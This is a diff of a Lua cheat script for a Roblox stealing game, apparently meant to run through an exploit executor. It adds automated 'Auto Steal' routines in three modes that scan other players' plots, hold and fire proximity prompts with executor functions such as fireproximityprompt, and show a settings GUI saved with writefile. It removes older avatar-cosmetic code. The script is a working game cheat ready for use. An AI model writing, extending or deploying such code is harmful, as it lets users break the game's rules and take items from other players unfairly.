+ local fired = false
+
+ -- ========== V2 = FULL BloodHounds executeStealAsync ==========
+ if ver == "V2" then
+ -- Phase 1: fire all holdCallbacks, wait HOLD_MIN (bar 0→1 over HOLD_MAX window)
+ for _, fn in ipairs(data.holdCallbacks or {}) do
+ task.spawn(function() pcall(fn) end)
+ end
+ local tHold = tick()
+ while A.enabled and (selectedStealMode == "Semi" or selectedStealMode == "V2") do
+ local elapsed = tick() - startTime
+ barSet(math.clamp(elapsed / HOLD_MAX, 0, 1), "STEALING")
+ if elapsed >= HOLD_MIN then break end
+ if not prompt.Parent then
+ A.state.active = false
+ A.state.phase = "idle"
+ data.ready = true
+ barReset()
+ return
+ end
+ -- abort nếu quá xa prime range
+ if distToAnimal(animalData) > (A.primeRange or 80) then
+ A.state.active = false
+ A.state.phase = "idle"
+ data.ready = true
+ barReset()
+ return
+ end
+ task.wait()
+ end
+
+ -- Phase 2: waitingRange — vào radius rồi trigger (BloodHounds exact)
+ A.state.phase = "waitingRange"
+ local alreadyInRange = distToAnimal(animalData) <= STEAL_RANGE
+ while A.enabled and (selectedStealMode == "Semi" or selectedStealMode == "V2") and prompt.Parent do
+ local elapsed = tick() - startTime
+ if elapsed > HOLD_MAX then break end
+ if distToAnimal(animalData) > (A.primeRange or 80) then break end
+ barSet(math.clamp(elapsed / HOLD_MAX, 0, 1), "STEALING")
+ if distToAnimal(animalData) <= STEAL_RANGE then
+ if not alreadyInRange then
+ task.wait(ENTRY_DELAY)
+ end
+ if A.enabled and (selectedStealMode == "Semi" or selectedStealMode == "V2") then
+ for _, fn in ipairs(data.triggerCallbacks or {}) do
+ task.spawn(function() pcall(fn) end)
+ end
+ -- BloodHounds chỉ dùng triggerCallbacks; giữ fireproximityprompt phụ
+ if fireproximityprompt then
+ pcall(function() fireproximityprompt(prompt) end)
+ end
+ pcall(function()
+ if _G.AutoCarrySpeed and _G.AutoCarrySpeed.WatchPickup then
+ _G.AutoCarrySpeed.WatchPickup(1.25)
+ end
+ end)
+ fired = true
+ end
+ if fired then
+ barSet(1, "SUCCESS")
+ -- 100% → 0 ngay, tiếp tục trong radius
+ barReset()
+ A.state.active = false
+ A.state.phase = "idle"
+ A.cooldown = 0
+ end
+ break
+ end
+ task.wait()
+ end
+ else
+ -- ========== V1 (giữ logic cũ Water-style 50% READY) ==========
+ for _, fn in ipairs(data.holdCallbacks or {}) do
+ task.spawn(function() pcall(fn) end)
+ end
+ A.state.phase = "holding"
+ while A.enabled and (selectedStealMode == "Semi" or selectedStealMode == "V2") do
+ local elapsed = tick() - startTime
+ barSet(math.clamp(elapsed / HOLD_MIN, 0, 1) * 0.5, "STEALING")
+ if elapsed >= HOLD_MIN then break end
+ if not prompt.Parent then break end
+ task.wait()
+ end
+ A.state.phase = "waitingRange"
+ barSet(0.5, "READY")
+ local alreadyInRange = distToAnimal(animalData) <= STEAL_RANGE
+ while A.enabled and (selectedStealMode == "Semi" or selectedStealMode == "V2") do
+ local elapsed = tick() - startTime
+ if elapsed > HOLD_MAX then break end
+ if not prompt or not prompt.Parent then break end
+ if distToAnimal(animalData) <= STEAL_RANGE then
+ if not alreadyInRange then
+ task.wait(ENTRY_DELAY)
+ end
+ if A.enabled and (selectedStealMode == "Semi" or selectedStealMode == "V2") then
+ for _, fn in ipairs(data.triggerCallbacks or {}) do
+ task.spawn(function() pcall(fn) end)
+ end
+ if fireproximityprompt then
+ pcall(function() fireproximityprompt(prompt, 1) end)
+ pcall(function() fireproximityprompt(prompt) end)
+ end
+ pcall(function()
+ if _G.AutoCarrySpeed and _G.AutoCarrySpeed.WatchPickup then
+ _G.AutoCarrySpeed.WatchPickup(1.25)
+ end
+ end)
+ fired = true
+ end
+ if fired then
+ barSet(1, "SUCCESS")
+ -- 100% → tiếp tục ngay (reset ở cuối executeSemi)
+ end
+ break
+ end
+ task.wait()
+ end
+ end
+
+ A.state.lastResult = fired and ("Stole " .. tostring(label)) or ("Missed window: " .. tostring(label))
+ A.state.active = false
+ A.state.phase = "idle"
+ A.state.lastResultTime = tick()
+ -- 100% → 0 ngay, không chờ cooldown dài — tiếp tục trong radius
+ if fired then
+ barSet(1, "SUCCESS")
+ end
+ barReset()
+ data.ready = true
+ end)
+ return true
+	end
+
+	local function ensureScanThread()
+ if A.scanThread then return end
+ A.scanThread = task.spawn(function()
+ while _G.AceSemiSteal do
+ if A.enabled or (selectedStealMode == "Semi" or selectedStealMode == "V2") then pcall(scanAllPlots) end
+ task.wait(5)
+ end
+ end)
+	end
+	_G.AceSemiAutoStealSetRadius = function(v)
+ local n = tonumber(v)
+ if n then A.radius = math.clamp(n, 1, 100) end
+	end
+	_G.AceSemiAutoStealStop = function()
+ A.enabled = false
+ if A.conn then A.conn:Disconnect(); A.conn = nil end
+ A.state.active = false
+ A.state.phase = "idle"
+ barReset()
+	end
+	_G.AceSemiAutoStealStart = function()
+ A.radius = math.clamp(tonumber(autoStealRadius) or A.radius or 10, 1, 100)
+ -- Water full profiles (Version1 / Version2)
+ local ver = (autoStealV2Version == "V2") and "V2" or "V1"
+ if ver == "V1" then
+ A.holdMin = 1.3
+ A.holdMax = 2.6
+ A.entryDelay = 0.05
+ A.cooldown = 0
+ A.primeRange = 80
+ else
+ A.holdMin = 1.3
+ A.holdMax = 2.6
+ A.entryDelay = 0.05
+ A.cooldown = 0
+ A.primeRange = 80
+ end
+ A.enabled = true
+ ensureSync()
+ ensureScanThread()
+ pcall(scanAllPlots)
+ if A.conn then A.conn:Disconnect(); A.conn = nil end
+ A.conn = RunService.Heartbeat:Connect(function()
+ if not A.enabled then return end
+ if (selectedStealMode ~= "Semi" and selectedStealMode ~= "V2") then _G.AceSemiAutoStealStop(); return end
+ if A.state.active then return end
+ local target = pickClosest()
+ if not target then return end
+ local prompt = findPromptForAnimal(target)
+ if prompt then executeSemi(prompt, target) end
+ end)
+	end
+	_G.AceSemiAutoStealSync = function()
+ if (selectedStealMode == "Semi" or selectedStealMode == "V2") and autoStealEnabled then
+ _G.AceSemiAutoStealStart()
+ else
+ _G.AceSemiAutoStealStop()
+ end
+	end
+end
+_G.__AceSetupSemiAutoSteal()
+_G.AceAutoStealSync = function()
+	-- UI: V1=Normal | V2=Semi Version1 | V3=Semi Version2 (BloodHounds) — KHÔNG dùng AceV3
+	if not autoStealEnabled then
+ if _G.AceNormalAutoStealStop then _G.AceNormalAutoStealStop() end
+ if _G.AceSemiAutoStealStop then _G.AceSemiAutoStealStop() end
+ if _G.AceV3AutoStealStop then pcall(_G.AceV3AutoStealStop) end
+ return
+	end
+	local mode = selectedStealMode
+	if mode == "V1" then mode = "Normal" end
+	if mode == "V2" then mode = "Semi"; autoStealV2Version = "V1" end
+	if mode == "V3" then
+ -- V3 nút = Semi Version 2 full BloodHounds
+ mode = "Semi"
+ autoStealV2Version = "V2"
+ selectedStealMode = "Semi"
+	end
+	if mode == "Normal" then
+ if _G.AceSemiAutoStealStop then _G.AceSemiAutoStealStop() end
+ if _G.AceV3AutoStealStop then pcall(_G.AceV3AutoStealStop) end
+ if _G.AceNormalAutoStealStart then _G.AceNormalAutoStealStart() end
+	elseif mode == "Semi" then
+ if _G.AceNormalAutoStealStop then _G.AceNormalAutoStealStop() end
+ if _G.AceV3AutoStealStop then pcall(_G.AceV3AutoStealStop) end
+ if _G.AceSemiAutoStealStart then _G.AceSemiAutoStealStart() end
+	end
 end
 
-local function clearVlonESkinObjects(character)
-    if not character then return end
-    for _, object in ipairs(character:GetDescendants()) do
-        if object:GetAttribute("_VlonESkin") then
-            pcall(function() object:Destroy() end)
-        end
-    end
+-- AUTO STEAL V3 (VYNX): proximity hold progress + decay
+do
+	local V3 = {enabled=false,conn=nil,progress=0,currentUid=nil,holding=false,holdPrompt=nil,cooldownUntil=0,lastHoldPulse=0}
+	_G.AceV3Steal = V3
+	local function v3Bar(p)
+ p = math.clamp(tonumber(p) or 0, 0, 1)
+ _G.AceStealBarProgress = p
+ pcall(function() if _G.StealBar and _G.StealBar.SetProgress then _G.StealBar.SetProgress(p) end end)
+	end
+	local function v3Release(prompt)
+ if not prompt then return end
+ pcall(function() if prompt.InputHoldEnd then prompt:InputHoldEnd() end end)
+	end
+	local function v3Hold(prompt)
+ if not prompt or not prompt.Parent then return end
+ pcall(function() if prompt.InputHoldBegin then prompt:InputHoldBegin() end end)
+ pcall(function() if fireproximityprompt then fireproximityprompt(prompt, 0) end end)
+	end
+	local function v3Trigger(prompt)
+ if not prompt then return end
+ pcall(function() if fireproximityprompt then fireproximityprompt(prompt, 1) end end)
+ pcall(function() if prompt.InputHoldEnd then prompt:InputHoldEnd() end end)
+	end
+	local function v3LiveDist(ad, hrp)
+ if not ad or not hrp then return math.huge end
+ local plots = workspace:FindFirstChild("Plots")
+ local plot = plots and plots:FindFirstChild(ad.plot)
+ local pods = plot and plot:FindFirstChild("AnimalPodiums")
+ local pod = pods and pods:FindFirstChild(ad.slot)
+ if pod then
+ local ok, pos = pcall(function() return pod:GetPivot().Position end)
+ if ok and pos then ad.worldPosition = pos; return (hrp.Position - pos).Magnitude end
+ end
+ if ad.worldPosition then return (hrp.Position - ad.worldPosition).Magnitude end
+ return math.huge
+	end
+	function _G.AceV3AutoStealStop()
+ V3.enabled = false
+ if V3.holdPrompt then v3Release(V3.holdPrompt) end
+ if V3.conn then pcall(function() V3.conn:Disconnect() end); V3.conn = nil end
+ V3.progress=0; V3.currentUid=nil; V3.holding=false; V3.holdPrompt=nil; V3.cooldownUntil=0
+ v3Bar(0)
+	end
+	function _G.AceV3AutoStealSync()
+ if V3.conn then
+ V3.enabled = true
+ return
+ end
+ V3.enabled=true; V3.progress=0; V3.currentUid=nil; V3.holding=false; V3.holdPrompt=nil; V3.cooldownUntil=0; V3.lastHoldPulse=0
+ -- VYNX: V3 dùng chung animal cache của Normal — ON scanner
+ pcall(function()
+ if _G.AceNormalSteal then
+ _G.AceNormalSteal.enabled = true
+ end
+ if _G.AceNormalAutoStealStart then
+ -- chỉ cần animals scan, không chạy doSteal Normal
+ end
+ end)
+ task.spawn(function()
+ while V3.enabled do
+ pcall(function()
+ local a = _G.AceNormalSteal
+ if not a then return end
+ a.animals = a.animals or {}
+ local plots = workspace:FindFirstChild("Plots")
+ if not plots then return end
+ local list = {}
+ for _, plot in ipairs(plots:GetChildren()) do
+ if plot:IsA("Model") then
+ local sign = plot:FindFirstChild("PlotSign")
+ local yb = sign and sign:FindFirstChild("YourBase")
+ local mine = yb and yb:IsA("BillboardGui") and yb.Enabled
+ if not mine then
+ local podiums = plot:FindFirstChild("AnimalPodiums")
+ if podiums then
+ for _, podium in ipairs(podiums:GetChildren()) do
+ if podium:IsA("Model") then
+ local base = podium:FindFirstChild("Base")
+ local spawn = base and base:FindFirstChild("Spawn")
+ if spawn then
+ table.insert(list, {
+ plot = plot.Name,
+ slot = podium.Name,
+ worldPosition = spawn.Position,
+ uid = plot.Name .. "_" .. podium.Name,
+ })
+ end
+ end
+ end
+ end
+ end
+ end
+ end
+ a.animals = list
+ end)
+ task.wait(2.5)
+ end
+ end)
+ V3.conn = RunService.Heartbeat:Connect(function(dt)
+ local mode = selectedStealMode
+ if mode == "V1" then mode = "Normal" end
+ if mode == "V2" then mode = "Semi" end
+ if not autoStealEnabled or mode ~= "V3" or not V3.enabled then
+ if V3.holdPrompt then v3Release(V3.holdPrompt) end
+ if V3.progress > 0 or V3.holding then
+ V3.progress=0; V3.currentUid=nil; V3.holding=false; V3.holdPrompt=nil; v3Bar(0)
+ end
+ return
+ end
+ if tick() < (V3.cooldownUntil or 0) then v3Bar(0); return end
+ local char = LP.Character
+ local hrp = char and (char:FindFirstChild("HumanoidRootPart") or char:FindFirstChild("UpperTorso"))
+ if not hrp then return end
+ local a = _G.AceNormalSteal
+ if a and (not a.animals or #a.animals == 0) and _G.AceNormalAutoStealStart then
+ -- ensure scanner has run
+ end
+ local target, bestDist = nil, math.huge
+ if a and a.animals then
+ for _, ad in ipairs(a.animals) do
+ local d = v3LiveDist(ad, hrp)
+ if d < bestDist then bestDist=d; target=ad end
+ end
+ end
+ local radius = tonumber(autoStealRadius) or (_G.AceNormalSteal and _G.AceNormalSteal.radius) or 60
+ if target and bestDist <= radius then
+ if V3.currentUid ~= target.uid then
+ if V3.holdPrompt then v3Release(V3.holdPrompt) end
+ V3.currentUid=target.uid; V3.progress=0; V3.holding=false; V3.holdPrompt=nil
+ end
+ local prompt = a and a.promptCache and a.promptCache[target.uid]
+ if (not prompt or not prompt.Parent) then
+ -- deep find like VYNX findPromptNormal
+ local plots = workspace:FindFirstChild("Plots")
+ local plot = plots and plots:FindFirstChild(target.plot)
+ local pods = plot and plot:FindFirstChild("AnimalPodiums")
+ local pod = pods and pods:FindFirstChild(target.slot)
+ local base = pod and pod:FindFirstChild("Base")
+ local spawn = base and base:FindFirstChild("Spawn")
+ if spawn then
+ local att = spawn:FindFirstChild("PromptAttachment")
+ if att then
+ for _, p in ipairs(att:GetChildren()) do
+ if p:IsA("ProximityPrompt") then prompt = p; break end
+ end
+ end
+ if not prompt then
+ for _, obj in ipairs(spawn:GetDescendants()) do
+ if obj:IsA("ProximityPrompt") then prompt = obj; break end
+ end
+ end
+ if prompt and a then a.promptCache[target.uid] = prompt end
+ end
+ end
+ local holdT = 1.4
+ local stopT = 0.35
+ if not prompt or not prompt.Parent then
+ V3.progress = math.clamp(V3.progress + (dt / holdT), 0, 1); v3Bar(V3.progress); return
+ end
+ V3.holdPrompt = prompt
+ local now = tick()
+ if (not V3.holding) or (now - (V3.lastHoldPulse or 0) > 0.1) then
+ V3.holding=true; V3.lastHoldPulse=now; v3Hold(prompt)
+ end
+ V3.progress = math.clamp(V3.progress + (dt / holdT), 0, 1)
+ v3Bar(V3.progress)
+ if V3.progress >= 1 then
+ v3Trigger(prompt)
+ -- 100% → 0 ngay, GIỮ target để đầy lại liền (không cần lại gần)
+ V3.progress = 0
+ V3.holding = false
+ V3.cooldownUntil = 0
+ v3Bar(0)
+ -- giữ currentUid + holdPrompt để frame sau tiếp tục hold
+ end
+ else
+ if V3.holding or V3.holdPrompt then v3Release(V3.holdPrompt); V3.holding=false; V3.holdPrompt=nil end
+ if V3.progress > 0 then
+ local stopT = 0.35
+ V3.progress = math.max(0, V3.progress - (dt / stopT)); v3Bar(V3.progress)
+ if V3.progress <= 0 then V3.currentUid=nil; v3Bar(0) end
+ end
+ end
+ end)
+	end
 end
 
-local function restoreVlonEBodyTransparency(character)
-    if not character then return end
-    for _, partName in ipairs({
-        "UpperTorso", "LowerTorso", "LeftUpperArm", "LeftLowerArm", "LeftHand",
-        "RightUpperArm", "RightLowerArm", "RightHand", "LeftUpperLeg", "LeftLowerLeg",
-        "LeftFoot", "RightUpperLeg", "RightLowerLeg", "RightFoot",
-    }) do
-        local part = character:FindFirstChild(partName)
-        if part and part:IsA("BasePart") then
-            part.Transparency = 0
-            part.LocalTransparencyModifier = 0
-        end
-    end
-end
 
-clearVlonESkinObjects(LP.Character)
-restoreVlonEBodyTransparency(LP.Character)
 
-_G._VlonEBodyType = _G._VlonEBodyType or "OFF"
-;(function()
-    local SCALE_VALUES = {
-        "BodyDepthScale", "BodyHeightScale", "BodyWidthScale",
-        "HeadScale", "BodyProportionScale", "BodyTypeScale",
-    }
-    local BODY_TYPES = {
-        WOMAN = {bundle = 239, fallback = {Torso = 86499666, RightArm = 86499698,
-            LeftArm = 86499716, LeftLeg = 86499753, RightLeg = 86499793}},
-        CLASSIC = {scale = {BodyTypeScale = 0, BodyProportionScale = 0,
-            BodyHeightScale = 1, BodyWidthScale = 1, BodyDepthScale = 1,
-            HeadScale = 1}},
-    }
-    _G._KawatanBodyTypes = BODY_TYPES
-    _G._KawatanBodyTypeOrder = {"OFF", "WOMAN", "CLASSIC"}
-    if _G._VlonEBodyType ~= "OFF" and not BODY_TYPES[_G._VlonEBodyType or ""] then
-        _G._VlonEBodyType = "OFF"
-    end
+-- ============================================================
+-- AUTO STEAL GUI
+-- ============================================================
+task.spawn(function()
+	local CONFIG_FILE = "ZenonetopHubAutoSteal"
+	local BackgroundIDs = {"89504528485163","108697485255882","71211662493854","118953269416540","106345334781345","103042929344358","126137370200580","129236724255771","109053968018578","76085007631338","99416158073201","126860692354524","73226092831324","90280869222992","90746158236678","107977050874654","124475159163140","117085976067902","76582249427748","131388128481309","106050493494582","71852104184395","84453255265251","98541566010518","118963313877514","82757811555212","130451097419605","129030262345273","76292842640935","92910922537368","105960347086002","116720305084998","90341354549871","72399600208480","81834484116440","135088241492683","90453834580322","90631990302263","109619268613730","88369503310562","80708025126373","102253425322931","135181794444219","111941119745474","138739435956313","92966351305582","127008542588565","81233250155347","77446891363466","93417009946836","102729289645203","113953274092851","116355482429334","133090961209841","84995781107338"}
 
-    local originalDescriptions = setmetatable({}, {__mode = "k"})
-    local originalScales       = setmetatable({}, {__mode = "k"})
-    local packageActive        = false
-    local scaleToken           = 0
+	local BASE_W, BASE_H, BASE_H_EXP = 300, 96, 240
+	local saved = {
+ panelOpen = true, pos = nil, scale = 1.0, locked = false, expanded = false,
+ bgIndex = 1, radius = 60, enabled = false, mode = "V1",
+	}
+	pcall(function()
+ if isfile and isfile(CONFIG_FILE) and readfile then
+ local d = HttpService:JSONDecode(readfile(CONFIG_FILE))
+ if type(d) == "table" then
+ saved.panelOpen = d.panelOpen ~= false
+ saved.locked = d.locked == true
+ saved.expanded = d.expanded == true
+ saved.scale = math.clamp(tonumber(d.scale) or 1, 0.5, 2.5)
+ saved.bgIndex = math.clamp(tonumber(d.bgIndex) or 1, 1, #BackgroundIDs)
+ saved.radius = tonumber(d.radius) or 60
+ saved.enabled = d.enabled == true
+ saved.mode = (d.mode == "V2" or d.mode == "V3") and d.mode or "V1"
+ if type(d.pos) == "table" then saved.pos = d.pos end
+ end
+ end
+	end)
+	autoStealRadius = tonumber(saved.radius) or 60
 
-    local function captureOriginal(character)
-        local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-        if not humanoid then return end
-        if not originalDescriptions[character] then
-            local ok, description = pcall(function() return humanoid:GetAppliedDescription() end)
-            if ok and description then originalDescriptions[character] = description:Clone() end
-        end
-        if not originalScales[character] then
-            local scales = {}
-            for _, name in ipairs(SCALE_VALUES) do
-                local value = humanoid:FindFirstChild(name)
-                if value then scales[name] = value.Value end
-            end
-            originalScales[character] = scales
-        end
-    end
-    _G._KawatanCaptureBody = captureOriginal
+	local main
+	local function saveVAS()
+ pcall(function()
+ if not writefile or not main then return end
+ local p = main.Position
+ saved.pos = { xs = p.X.Scale, xo = p.X.Offset, ys = p.Y.Scale, yo = p.Y.Offset }
+ local uiMode = "V1"
+ if selectedStealMode == "Semi" or selectedStealMode == "V2" then
+ uiMode = (autoStealV2Version == "V2") and "V3" or "V2"
+ elseif selectedStealMode == "V3" then
+ uiMode = "V3"
+ end
+ writefile(CONFIG_FILE, HttpService:JSONEncode({
+ panelOpen = main.Visible,
+ locked = saved.locked,
+ expanded = saved.expanded,
+ scale = saved.scale,
+ pos = saved.pos,
+ bgIndex = saved.bgIndex,
+ radius = tonumber(autoStealRadius) or 60,
+ enabled = autoStealEnabled == true,
+ mode = uiMode,
+ }))
+ end)
+	end
 
-    local function getOriginalDescription(character)
-        local saved = originalDescriptions[character]
-        if saved then return saved:Clone() end
-        local ok, description = pcall(function()
-            return Players:GetHumanoidDescriptionFromUserId(LP.UserId)
-        end)
-        if ok and description then return description end
-        return nil
-    end
+	local parent = (typeof(gethui) == "function" and gethui()) or game:GetService("CoreGui")
+	pcall(function()
+ local o = parent:FindFirstChild("ZenonetopAutoStealGui"); if o then o:Destroy() end
+ local b = PlayerGui:FindFirstChild("ZenonetopAutoStealBarGui"); if b then b:Destroy() end
+	end)
 
-    local function writeScales(character, scales)
-        local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-        if not humanoid or not scales then return end
-        for name, target in pairs(scales) do
-            local value = humanoid:FindFirstChild(name)
-            if value and value:IsA("NumberValue") and value.Value ~= target then
-                pcall(function() value.Value = target end)
-            end
-        end
-    end
+	local gui = Instance.new("ScreenGui")
+	gui.Name = "ZenonetopAutoStealGui"
+	gui.Enabled = false -- disabled: menu-only steal
+	gui.ResetOnSpawn = false
+	gui.IgnoreGuiInset = true
+	gui.DisplayOrder = 50
+	pcall(function() gui.Parent = parent end)
+	if not gui.Parent then gui.Parent = PlayerGui end
 
-    local function watchScales(character, scales)
-        scaleToken = scaleToken + 1
-        local token = scaleToken
-        task.spawn(function()
-            while token == scaleToken and character.Parent do
-                writeScales(character, scales)
-                task.wait(0.5)
-            end
-        end)
-    end
+	local function corner(o, r)
+ local c = Instance.new("UICorner"); c.CornerRadius = UDim.new(0, r or 10); c.Parent = o
+	end
+	local COL = {
+ bg = Color3.fromRGB(10,10,12), header = Color3.fromRGB(16,16,18), row = Color3.fromRGB(22,22,26),
+ stroke = Color3.fromRGB(50,50,58), white = Color3.fromRGB(240,240,245), dim = Color3.fromRGB(140,140,150),
+ green = Color3.fromRGB(70,220,120), greenBg = Color3.fromRGB(20,55,35), off = Color3.fromRGB(40,40,48),
+ bar = Color3.fromRGB(180,180,190), barBg = Color3.fromRGB(28,28,32),
+	}
 
-    local function restoreScales(character)
-        scaleToken = scaleToken + 1
-        writeScales(character, originalScales[character])
-    end
+	main = Instance.new("Frame", gui)
+	main.Size = UDim2.fromOffset(BASE_W, saved.expanded and BASE_H_EXP or BASE_H)
+	main.BackgroundColor3 = COL.bg
+	main.BorderSizePixel = 0
+	main.Active = true
+	main.Visible = saved.panelOpen ~= false
+	main.ClipsDescendants = true
+	main.ZIndex = 60
+	corner(main, 12)
+	Instance.new("UIStroke", main).Color = COL.stroke
 
-    local function resolvePackageParts(spec)
-        local result = {}
-        for property, id in pairs(spec.fallback or {}) do result[property] = id end
-        if not spec.bundle then return result end
-        local ok, details = pcall(function()
-            return game:GetService("AssetService"):GetBundleDetailsAsync(spec.bundle)
-        end)
-        if ok and type(details) == "table" then
-            local valid = {Torso = true, RightArm = true, LeftArm = true,
-                LeftLeg = true, RightLeg = true}
-            for _, item in ipairs(details.Items or {}) do
-                local property = tostring(item.AssetType or ""):gsub("^Enum%.AvatarAssetType%.", "")
-                if valid[property] and item.Id then result[property] = item.Id end
-            end
-        end
-        return result
-    end
+	local bgImg = Instance.new("ImageLabel", main)
+	bgImg.Size = UDim2.fromScale(1,1)
+	bgImg.BackgroundTransparency = 1
+	bgImg.ImageTransparency = 0.35
+	bgImg.ScaleType = Enum.ScaleType.Crop
+	bgImg.ZIndex = 60
+	bgImg.Image = "rbxassetid://" .. BackgroundIDs[saved.bgIndex]
+	corner(bgImg, 12)
 
-    local SWAPPABLE = {
-        {"UpperTorso", Enum.BodyPartR15.UpperTorso},
-        {"LowerTorso", Enum.BodyPartR15.LowerTorso},
-        {"LeftUpperLeg", Enum.BodyPartR15.LeftUpperLeg},
-        {"LeftLowerLeg", Enum.BodyPartR15.LeftLowerLeg},
-        {"LeftFoot", Enum.BodyPartR15.LeftFoot},
-        {"RightUpperLeg", Enum.BodyPartR15.RightUpperLeg},
-        {"RightLowerLeg", Enum.BodyPartR15.RightLowerLeg},
-        {"RightFoot", Enum.BodyPartR15.RightFoot},
-    }
+	local uiScale = Instance.new("UIScale", main)
+	uiScale.Scale = saved.scale
+	if type(saved.pos) == "table" then
+ main.Position = UDim2.new(tonumber(saved.pos.xs) or 0.5, tonumber(saved.pos.xo) or -140, tonumber(saved.pos.ys) or 0.12, tonumber(saved.pos.yo) or 0)
+	else
+ main.Position = UDim2.new(0.5, -140, 0.12, 0)
+	end
 
-    local function buildRig(description)
-        local ok, rig = pcall(function()
-            return Players:CreateHumanoidModelFromDescriptionAsync(description, Enum.HumanoidRigType.R15)
-        end)
-        if not ok or not rig then
-            ok, rig = pcall(function()
-                return Players:CreateHumanoidModelFromDescription(description, Enum.HumanoidRigType.R15)
-            end)
-        end
-        if ok then return rig end
-        return nil
-    end
+	local header = Instance.new("Frame", main)
+	header.Size = UDim2.new(1,0,0,28)
+	header.BackgroundColor3 = COL.header
+	header.BackgroundTransparency = 0.25
+	header.BorderSizePixel = 0
+	header.ZIndex = 61
+	corner(header, 12)
 
-    local function reassertCosmetics(character)
-        task.defer(function()
-            if _G._RaVeKorbloxMode ~= "Off" then
-                pcall(_G._RaVeApplyKorblox, _G._RaVeKorbloxMode)
-            end
-            local wantHeadless = _G._VlonEStandaloneHeadless == true
-            if vloneSkinEnabled then
-                wantHeadless = wantHeadless or getVlonESkin().headless ~= false
-            end
-            if wantHeadless and _G._KawatanSetHeadless then
-                pcall(_G._KawatanSetHeadless, character, true)
-            end
-        end)
-    end
+	local title = Instance.new("TextLabel", header)
+	title.Size = UDim2.new(0, 72, 1, 0)
+	title.Position = UDim2.fromOffset(8, 0)
+	title.BackgroundTransparency = 1
+	title.Text = "Auto Steal"
+	title.TextColor3 = COL.white
+	title.Font = Enum.Font.GothamBold
+	title.TextSize = 11
+	title.TextXAlignment = Enum.TextXAlignment.Left
+	title.ZIndex = 62
 
-    local function swapParts(character, humanoid, description)
-        local rig = buildRig(description)
-        if not rig then return false end
-        for _, entry in ipairs(SWAPPABLE) do
-            local source = rig:FindFirstChild(entry[1])
-            if source and source:IsA("BasePart") then
-                local replacement = source:Clone()
-                local replaced = false
-                pcall(function() replaced = humanoid:ReplaceBodyPartR15(entry[2], replacement) end)
-                if not replaced and replacement.Parent == nil then replacement:Destroy() end
-            end
-        end
-        rig:Destroy()
-        reassertCosmetics(character)
-        return true
-    end
+	local modeBtns = {}
+	for i, name in ipairs({"V1","V2","V3"}) do
+ local b = Instance.new("TextButton", header)
+ b.Size = UDim2.fromOffset(26, 20)
+ b.Position = UDim2.new(0, 78 + (i-1)*28, 0.5, -10)
+ b.BackgroundColor3 = COL.row
+ b.Text = name
+ b.TextColor3 = COL.white
+ b.Font = Enum.Font.GothamBold
+ b.TextSize = 10
+ b.ZIndex = 63
+ b.AutoButtonColor = false
+ corner(b, 6)
+ modeBtns[name] = b
+	end
 
-    local function restorePackage(character, humanoid)
-        if not packageActive then return true end
-        local description = getOriginalDescription(character)
-        if not description then return false end
-        local ok = swapParts(character, humanoid, description)
-        if ok then packageActive = false end
-        return ok
-    end
+	local lockBtn = Instance.new("TextButton", header)
+	lockBtn.Size = UDim2.fromOffset(22, 22)
+	lockBtn.Position = UDim2.new(1, -92, 0.5, -11)
+	lockBtn.BackgroundColor3 = Color3.fromRGB(28,28,32)
+	lockBtn.Text = saved.locked and "🔒" or "🔓"
+	lockBtn.TextSize = 11
+	lockBtn.ZIndex = 63
+	corner(lockBtn, 6)
 
-    local function applyPackage(character, humanoid, spec)
-        local description
-        pcall(function() description = humanoid:GetAppliedDescription() end)
-        if not description then description = getOriginalDescription(character) end
-        if not description then return false end
-        for property, id in pairs(resolvePackageParts(spec)) do
-            pcall(function() description[property] = id end)
-        end
-        local ok = swapParts(character, humanoid, description)
-        if ok then packageActive = true end
-        return ok
-    end
+	local onBtn = Instance.new("TextButton", header)
+	onBtn.Size = UDim2.fromOffset(40, 20)
+	onBtn.Position = UDim2.new(1, -66, 0.5, -10)
+	onBtn.BackgroundColor3 = COL.off
+	onBtn.Text = "OFF"
+	onBtn.TextColor3 = COL.white
+	onBtn.Font = Enum.Font.GothamBold
+	onBtn.TextSize = 10
+	onBtn.ZIndex = 63
+	onBtn.AutoButtonColor = false
+	corner(onBtn, 10)
 
-    setVlonEBodyType = function(mode)
-        if mode ~= "OFF" and not BODY_TYPES[mode] then mode = "OFF" end
-        _G._VlonEBodyType = mode
+	local expBtn = Instance.new("TextButton", header)
+	expBtn.Size = UDim2.fromOffset(22, 22)
+	expBtn.Position = UDim2.new(1, -24, 0.5, -11)
+	expBtn.BackgroundColor3 = Color3.fromRGB(28,28,32)
+	expBtn.Text = saved.expanded and "−" or "+"
+	expBtn.TextColor3 = COL.white
+	expBtn.Font = Enum.Font.GothamBold
+	expBtn.TextSize = 14
+	expBtn.ZIndex = 63
+	corner(expBtn, 6)
 
-        local character = LP.Character
-        local humanoid = character and character:FindFirstChildOfClass("Humanoid")
-        if not humanoid then return false end
-        captureOriginal(character)
-        if humanoid.RigType ~= Enum.HumanoidRigType.R15 then return false end
+	local body = Instance.new("Frame", main)
+	body.Size = UDim2.new(1, -16, 0, 44)
+	body.Position = UDim2.fromOffset(8, 30)
+	body.BackgroundTransparency = 1
+	body.ZIndex = 61
 
-        restoreScales(character)
-        restorePackage(character, humanoid)
-        if mode == "OFF" then
-            reassertCosmetics(character)
-            return true
-        end
+	-- % steal bar — to, rõ, đẹp
+	local statusLbl = Instance.new("TextLabel", body)
+	statusLbl.Name = "Percent"
+	statusLbl.Size = UDim2.new(0.55, 0, 0, 22)
+	statusLbl.Position = UDim2.fromOffset(0, 0)
+	statusLbl.BackgroundTransparency = 1
+	statusLbl.Text = "0%"
+	statusLbl.TextColor3 = Color3.fromRGB(255, 255, 255)
+	statusLbl.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+	statusLbl.TextStrokeTransparency = 0.2
+	statusLbl.Font = Enum.Font.GothamBlack
+	statusLbl.TextSize = 20
+	statusLbl.TextXAlignment = Enum.TextXAlignment.Left
+	statusLbl.ZIndex = 64
 
-        local spec = BODY_TYPES[mode]
-        local ok = true
-        if spec.bundle then ok = applyPackage(character, humanoid, spec) end
-        if spec.scale then
-            writeScales(character, spec.scale)
-            watchScales(character, spec.scale)
-        end
-        return ok
-    end
+	local radiusLbl = Instance.new("TextLabel", body)
+	radiusLbl.Size = UDim2.new(0.45, 0, 0, 16)
+	radiusLbl.Position = UDim2.new(0.55, 0, 0, 3)
+	radiusLbl.BackgroundTransparency = 1
+	radiusLbl.Text = "Radius: 60"
+	radiusLbl.TextColor3 = COL.dim
+	radiusLbl.Font = Enum.Font.GothamBold
